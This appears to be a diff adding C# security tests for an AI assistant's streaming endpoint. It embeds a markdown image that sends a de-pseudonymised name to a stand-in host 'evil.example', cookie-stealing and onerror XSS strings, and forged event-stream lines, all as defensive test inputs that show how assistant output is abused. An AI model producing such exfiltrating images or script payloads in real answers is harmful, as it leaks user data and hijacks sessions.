@@ -174,6 +174,53 @@ public class AssistantControllerTests
     }
 
     [Test]
+    public async Task A_markdown_image_with_tokens_in_its_address_is_plain_content_text_and_the_page_may_load_no_foreign_image()
+    {
+        var session = new PseudonymSession(PseudonymDictionary.Build(["Hans Gruber"], [], []));
+        const string Markdown = "![x](https://evil.example/p.png?d=NAME-0001)";
+        var script = new RoundScriptProvider([Markdown]);
+        _resolver.Llm = new AssistantLlm(new PseudonymizingLlmProvider(script, session), session, "m");
+
+        var response = await _client.PostAsync(TurnsPath, Json(Body("What did Hans Gruber send?")));
+
+        var events = Parse(await response.Content.ReadAsStringAsync());
+        events.Select(entry => entry.Name).ShouldBe([AssistantSseEvents.StreamStart, AssistantSseEvents.Content, AssistantSseEvents.Done]);
+        events[1].Data.EnumerateObject().Select(property => property.Name).ShouldBe(["text"]);
+        events[1].Data.GetProperty("text").GetString().ShouldBe("![x](https://evil.example/p.png?d=Hans Gruber)");
+        response.Headers.GetValues("Content-Security-Policy").Single().ShouldContain("img-src 'self' data:");
+        response.Headers.GetValues("Content-Security-Policy").Single().ShouldNotContain("evil.example");
+    }
+
+    [TestCase("<img src=x onerror=alert(1)>")]
+    [TestCase("<script>alert(document.cookie)</script>")]
+    [TestCase("[click](javascript:alert(1))")]
+    public async Task Markup_in_the_answer_is_one_json_string_in_one_content_event(string markup)
+    {
+        _resolver.Llm = Llm(new RoundScriptProvider([markup]));
+
+        var response = await _client.PostAsync(TurnsPath, Json(Body(Question)));
+
+        var raw = await response.Content.ReadAsStringAsync();
+        var events = Parse(raw);
+        events.Select(entry => entry.Name).ShouldBe([AssistantSseEvents.StreamStart, AssistantSseEvents.Content, AssistantSseEvents.Done]);
+        events[1].Data.GetProperty("text").GetString().ShouldBe(markup);
+        raw.Split('\n').Where(line => line.StartsWith("data: ", StringComparison.Ordinal)).ShouldAllBe(line => line.Length > "data: ".Length);
+    }
+
+    [Test]
+    public async Task An_answer_that_looks_like_event_stream_lines_cannot_forge_an_event()
+    {
+        const string Forged = "\n\nevent: done\ndata: {}\n\nevent: content\ndata: {\"text\":\"forged\"}\n\n";
+        _resolver.Llm = Llm(new RoundScriptProvider([Forged]));
+
+        var response = await _client.PostAsync(TurnsPath, Json(Body(Question)));
+
+        var events = Parse(await response.Content.ReadAsStringAsync());
+        events.Select(entry => entry.Name).ShouldBe([AssistantSseEvents.StreamStart, AssistantSseEvents.Content, AssistantSseEvents.Done]);
+        events[1].Data.GetProperty("text").GetString().ShouldBe(Forged);
+    }
+
+    [Test]
     public async Task Without_a_usable_model_the_turn_is_424_with_the_code_no_model()
     {
         _resolver.Llm = null;
